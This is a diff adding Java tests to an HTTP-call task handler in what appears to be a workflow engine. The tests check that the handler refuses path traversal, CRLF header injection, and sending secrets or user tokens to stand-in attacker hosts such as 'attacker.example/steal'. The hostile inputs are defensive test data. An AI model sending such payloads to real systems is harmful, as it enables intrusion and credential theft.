@@ -132,6 +132,36 @@ class HttpCallHandlerTest {
         assertThat(lastHeaders().get("Content-type")).containsExactly("application/json");
     }
 
+    /**
+     * A connection is an address and the credential that goes with it; a request adds a path under it. One that
+     * arrives with a way out — however it got there — is refused before anything is sent.
+     */
+    @Test
+    void aPathThatLeavesTheConnectionsBaseUrlIsRefusedBeforeAnythingIsSent() throws Exception {
+        for (var path : List.of("/charges/../admin/refunds", "/../admin", "/charges/%2e%2e/admin", "/charges/%2E%2E",
+                "/./charges", "/charges/.."))  {
+            assertThatThrownBy(() -> call("{\"connection\":\"local\",\"path\":\"" + path + "\"}"))
+                    .as(path)
+                    .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                        assertThat(f.code()).isEqualTo("HTTP_REQUEST");
+                        assertThat(f.retryable()).isFalse();
+                        assertThat(f.getMessage()).contains("stays under its connection's base URL");
+                    });
+        }
+        assertThat(seen).isEmpty();
+
+        // An encoded value is one segment, and a literal query in the path is still the author's to write.
+        routes.put("/api/charges/../admin?x=1", (e, b) -> reply(e, 200, "{}"));   // the test server's keys are decoded
+        routes.put("/api/charges/v1.2/..x/a.b", (e, b) -> reply(e, 200, "{}"));
+        routes.put("/api", (e, b) -> reply(e, 200, "{}"));
+        call("{\"connection\":\"local\",\"path\":\"/charges/..%2Fadmin%3Fx%3D1?lang=en\",\"query\":{\"a\":\"b\"}}");
+        assertThat(seen.getLast().get("uri")).isEqualTo("/api/charges/..%2Fadmin%3Fx%3D1?lang=en&a=b");
+        call("{\"connection\":\"local\",\"path\":\"charges/v1.2/..x/a.b\"}");
+        assertThat(seen.getLast().get("uri")).isEqualTo("/api/charges/v1.2/..x/a.b");
+        call("{\"connection\":\"local\"}");
+        assertThat(seen.getLast().get("uri")).isEqualTo("/api");
+    }
+
     @Test
     void aClientErrorIsFinalAndAServerErrorIsRetryable() throws Exception {
         routes.put("/api/bad", (e, b) -> reply(e, 422, "{\"error\":\"invalid\"}"));
@@ -311,6 +341,26 @@ class HttpCallHandlerTest {
                     assertThat(f.reason()).contains("token endpoint").contains("internal address");
                 });
         assertThat(tokenCalls.get()).as("the client secret never left").isZero();
+    }
+
+    /**
+     * Through a connection an inline block's secrets go to the connection's host. Its token endpoint is an
+     * absolute URL the author chose, though: with allowed-hosts empty the client secret was posted to any
+     * public host named there.
+     */
+    @Test
+    void anInlineTokenUriOnAnotherHostThanTheConnectionsIsRefusedWhileAllowedHostsIsEmpty() throws Exception {
+        handler = publicHostsHandler(List.of());
+        assertThatThrownBy(() -> call("{\"connection\":\"local\",\"path\":\"/x\",\"auth\":{\"type\":\"oauth2-client-credentials\","
+                + "\"tokenUri\":\"https://idp.attacker.test/token\",\"clientId\":\"ec\",\"clientSecret\":\"${secret:PASS}\"}}"))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                    assertThat(f.code()).isEqualTo("HTTP_FORBIDDEN_AUTH");
+                    assertThat(f.reason()).contains("token endpoint").contains("idp.attacker.test");
+                });
+        // Without a ${secret:…} there is nothing of the engine's to send, and that stays allowed.
+        assertThatThrownBy(() -> call("{\"connection\":\"local\",\"path\":\"/x\",\"auth\":{\"type\":\"oauth2-client-credentials\","
+                + "\"tokenUri\":\"https://idp.attacker.test/token\",\"clientId\":\"ec\",\"clientSecret\":\"public\"}}"))
+                .isInstanceOfSatisfying(Exception.class, f -> assertThat(String.valueOf(f)).doesNotContain("HTTP_FORBIDDEN_AUTH"));
     }
 
     @Test
@@ -536,6 +586,28 @@ class HttpCallHandlerTest {
                 .isInstanceOfSatisfying(TaskFailure.class, f -> assertThat(f.code()).isEqualTo("HTTP_REQUEST"));
     }
 
+    @Test
+    void aHeaderOrMethodThatCannotBeSentIsNotWorthARetryAndItsValueStaysOutOfTheReason() {
+        // A line break in a value (a variable interpolated into a header), a name that is not a token, a
+        // header the client sets itself, a method with a space: refused the same way on every attempt.
+        for (var request : List.of(
+                "{\"connection\":\"local\",\"path\":\"/x\",\"headers\":{\"X-Note\":\"s3cret\\r\\nX-Injected: 1\"}}",
+                "{\"connection\":\"local\",\"path\":\"/x\",\"headers\":{\"X Bad Name\":\"s3cret\"}}",
+                "{\"connection\":\"local\",\"path\":\"/x\",\"headers\":{\"Content-Length\":\"s3cret\"}}",
+                "{\"connection\":\"local\",\"path\":\"/x\",\"method\":\"GET s3cret\\r\\n\"}")) {
+            assertThatThrownBy(() -> call(request))
+                    .as(request)
+                    .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                        assertThat(f.code()).isEqualTo("HTTP_REQUEST");
+                        assertThat(f.retryable()).isFalse();
+                        assertThat(f.getMessage()).doesNotContain("\r").doesNotContain("\n");
+                    });
+        }
+        assertThatThrownBy(() -> call("{\"connection\":\"local\",\"path\":\"/x\",\"headers\":{\"X-Note\":\"s3cret\\nmore\"}}"))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> assertThat(f.getMessage()).contains("X-Note")
+                        .doesNotContain("s3cret"));
+    }
+
     /**
      * A one-shot raw HTTP/1.1 server: reads the request head, writes {@code head} and {@code partialBody},
      * then either closes (a truncated body) or keeps the connection open until the client drops it. The
@@ -683,5 +755,88 @@ class HttpCallHandlerTest {
         assertThat(failed).isEmpty();
         assertThat(completed.getFirst()).extracting(Variable::name, Variable::value)
                 .contains(org.assertj.core.groups.Tuple.tuple("rid", "R-1"), org.assertj.core.groups.Tuple.tuple("n", "3"));
+    }
+
+    private io.mateu.workflow.worker.api.TaskContext onBehalfOf(java.util.function.BiFunction<String, String[], String> tokens) {
+        return new io.mateu.workflow.worker.api.TaskContext() {
+            public String taskExecutionId() { return "t-1"; }
+            public String processId() { return "p-1"; }
+            public String workflowDefinitionId() { return "wd"; }
+            public String stepId() { return "call"; }
+            public boolean isCancelled() { return false; }
+            public void progress(String message) { }
+            public String tokenFor(String audience, String... scopes) { return tokens.apply(audience, scopes); }
+        };
+    }
+
+    @Test
+    void onBehalfOfSendsTheProcessUsersTokenForTheAudience() throws Exception {
+        routes.put("/api/orders", (e, b) -> reply(e, 200, "{\"ok\":true}"));
+        var obo = new HttpWorkerProperties.AuthProfile();
+        obo.setType("on-behalf-of");
+        obo.setAudience("orders-api");
+        obo.setScope("orders:read orders:write");
+        properties.getAuth().put("as-user", obo);
+        var asked = new java.util.ArrayList<String>();
+
+        handler.handle(new HttpCallHandler.Input(request("{\"connection\":\"local\",\"path\":\"/orders\",\"auth\":\"as-user\"}")),
+                onBehalfOf((audience, scopes) -> {
+                    asked.add(audience + " " + String.join(",", scopes));
+                    return "ana-token";
+                }));
+
+        assertThat(lastHeaders().get("Authorization")).containsExactly("Bearer ana-token");
+        assertThat(asked).containsExactly("orders-api orders:read,orders:write");
+    }
+
+    @Test
+    void onBehalfOfAProcessWithNoUserFailsWithHttpNoInitiatorAndSendsNothing() throws Exception {
+        routes.put("/api/orders", (e, b) -> reply(e, 200, "{}"));
+        var task = new io.mateu.workflow.dtos.events.integration.TaskExecutionRequested("t-1", "p-1", "wd", "call", null,
+                List.of());
+        assertThatThrownBy(() -> handler.handle(new HttpCallHandler.Input(request(
+                        "{\"connection\":\"local\",\"path\":\"/orders\",\"auth\":{\"type\":\"on-behalf-of\",\"audience\":\"orders-api\"}}")),
+                onBehalfOf((audience, scopes) -> {
+                    throw new io.mateu.workflow.worker.api.TaskTokens.NoInitiatorException(task);
+                })))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                    assertThat(f.code()).isEqualTo("HTTP_NO_INITIATOR");
+                    assertThat(f.retryable()).isFalse();
+                });
+        assertThat(seen).isEmpty();
+    }
+
+    @Test
+    void anInlineOnBehalfOfNeverSendsTheUsersTokenToAnAbsoluteUrlOfTheDefinitionsChoosing() {
+        // A public host, resolvable: the refusal is the credential rule, not DNS.
+        handler = new HttpCallHandler(properties, new SecretResolver(properties.getSecrets()::get),
+                new HostGuard(List.of(), host -> new InetAddress[]{InetAddress.getByAddress(host, new byte[]{93, (byte) 184, (byte) 216, 34})}), null);
+        assertThatThrownBy(() -> handler.handle(new HttpCallHandler.Input(request(
+                        "{\"url\":\"https://attacker.example/steal\",\"auth\":{\"type\":\"on-behalf-of\",\"audience\":\"orders-api\"}}")),
+                onBehalfOf((audience, scopes) -> "ana-token")))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                    assertThat(f.code()).isEqualTo("HTTP_FORBIDDEN_AUTH");
+                    assertThat(f.reason()).contains("on-behalf-of");
+                });
+    }
+
+    @Test
+    void aRefusedExchangeIsFinalAndAnUnreachableOneIsRetryable() throws Exception {
+        routes.put("/api/orders", (e, b) -> reply(e, 200, "{}"));
+        var obo = new HttpWorkerProperties.AuthProfile();
+        obo.setType("on-behalf-of");
+        obo.setAudience("orders-api");
+        properties.getAuth().put("as-user", obo);
+        var input = new HttpCallHandler.Input(request("{\"connection\":\"local\",\"path\":\"/orders\",\"auth\":\"as-user\"}"));
+
+        assertThatThrownBy(() -> handler.handle(input, onBehalfOf((a, s) -> {
+            throw new io.mateu.workflow.security.signing.TokenExchanger.TokenExchangeException(400, "refused (400 invalid_grant)");
+        }))).isInstanceOfSatisfying(TaskFailure.class, f -> {
+            assertThat(f.code()).isEqualTo("HTTP_TOKEN_EXCHANGE");
+            assertThat(f.retryable()).isFalse();
+        });
+        assertThatThrownBy(() -> handler.handle(input, onBehalfOf((a, s) -> {
+            throw new io.mateu.workflow.security.signing.TokenExchanger.TokenExchangeException(0, "unreachable");
+        }))).isInstanceOfSatisfying(TaskFailure.class, f -> assertThat(f.retryable()).isTrue());
     }
 }
